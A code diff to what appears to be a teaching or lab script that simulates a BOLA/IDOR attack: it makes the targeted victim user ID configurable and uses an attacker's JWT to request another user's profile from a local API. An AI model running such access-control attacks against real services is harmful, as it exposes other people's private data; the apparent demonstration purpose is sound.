@@ -8,10 +8,14 @@ import json
 import requests
 import sys
 
-def run_bola_attack(target_url: str, attacker_token: str):
+def run_bola_attack(target_url: str, attacker_token: str, target_user_id: int = 2):
     """
-    Execute BOLA attack: Try to access Rachidatou's profile (ID: 2)
-    using Marmoha's credentials.
+    Execute BOLA attack: Try to access target user's profile.
+    
+    Args:
+        target_url: API base URL
+        attacker_token: Attacker's JWT token
+        target_user_id: ID of the user to target (default: 2)
     """
     try:
         # Remplacer localhost par 127.0.0.1 pour éviter les problèmes de résolution DNS
@@ -19,9 +23,6 @@ def run_bola_attack(target_url: str, attacker_token: str):
         
         # Determine API version from URL BEFORE modifying it
         api_version = "v1" if "/v1" in target_url else "v2"
-        
-        # Target: Rachidatou (ID: 2)
-        target_user_id = 2
         
         # Build the URL correctly
         if api_version == "v1":
@@ -102,10 +103,11 @@ def main():
     parser = argparse.ArgumentParser(description="BOLA/IDOR Attack Simulation")
     parser.add_argument("--target", required=True, help="Target API URL (e.g., http://localhost:8000/v1)")
     parser.add_argument("--token", required=True, help="Attacker's authentication token")
+    parser.add_argument("--victim-id", type=int, default=2, help="Target user ID to attack (default: 2)")
     
     args = parser.parse_args()
     
-    result = run_bola_attack(args.target, args.token)
+    result = run_bola_attack(args.target, args.token, args.victim_id)
     print(json.dumps(result, indent=2))
     
     sys.exit(0 if result["success"] else 1)
